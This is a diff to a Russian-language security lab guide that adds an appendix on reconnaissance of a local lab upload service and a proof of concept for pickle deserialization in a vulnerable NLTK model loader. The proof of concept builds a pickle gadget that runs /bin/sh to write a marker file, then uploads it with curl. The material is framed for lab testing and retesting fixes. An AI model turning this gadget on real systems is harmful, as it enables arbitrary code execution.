@@ -188,3 +188,33 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "im
 
 
 **Уточнение о regression tests:** BrokenLabCveTests предназначен для воспроизведения уязвимой версии NLTK 3.9.4 и Requests 2.30.0 в ветке broken. Он не является тестом исправления и не должен запускаться как pass-критерий на patched checkout. На исправленном deployment повторите тот же payload A.1, проверьте фактическую версию NLTK и отсутствие marker. Добавьте отдельный patched regression test, который подтверждает безопасный отказ без исполнения pickle gadget; не копируйте vulnerable assertion о появлении marker.
+
+
+## Приложение B. CLI-разведка загрузчика и границы безопасного pickle PoC
+
+```bash
+export LAB_HOST='127.0.0.1'
+export LAB_BASE="http://$LAB_HOST:8001"
+nmap -n -Pn -sT -sV -p 8001 "$LAB_HOST"
+whatweb -a 1 "$LAB_BASE/"
+curl -sS "$LAB_BASE/" -o lab06-index.html
+grep -Ein '<form|type=.file|enctype=.multipart/form-data|model|upload' lab06-index.html
+python3 - <<'PY'
+import pickle, subprocess
+class Marker:
+    def __reduce__(self):
+        return subprocess.check_output, (["/bin/sh", "-c", "printf NLTK-LAB-MARKER > /tmp/nltk-lab-marker"],)
+with open("lab06-benign-model.pkl", "wb") as stream:
+    pickle.dump(Marker(), stream)
+PY
+sha256sum lab06-benign-model.pkl
+file lab06-benign-model.pkl
+curl -sS -i -b reader.cookies \
+  -F 'model=@lab06-benign-model.pkl;filename=lab06-benign-model.pkl;type=application/octet-stream' \
+  "$LAB_BASE/_lab/cve/nltk-model/"
+rm -f lab06-benign-model.pkl
+```
+
+Nmap/WhatWeb определяют сервис; `grep` ищет публичные upload forms. Если обычный пользовательский workflow не загружает NLTK-модели, зафиксируйте это как ограничение Blackbox: специальный endpoint подтверждает upstream-компонент, а не достижимость через штатную бизнес-функцию. Python создаёт только учебный pickle с фиксированным marker; `sha256sum` фиксирует хэш, `file` определяет формат, `curl -F` отправляет multipart-поле `model`. Успех — ответ с `deserialization_path=TransitionParser.parse` и ожидаемым proof.
+
+Не используйте чужие pickle, чтение файлов, секретов или сетевые вызовы. Удалите локальный payload после запроса; серверная fixture удаляет marker в блоке очистки. Retest: на исправленной версии NLTK marker не создаётся, небезопасный путь десериализации недостижим; отдельно подтвердите штатную загрузку допустимых данных.
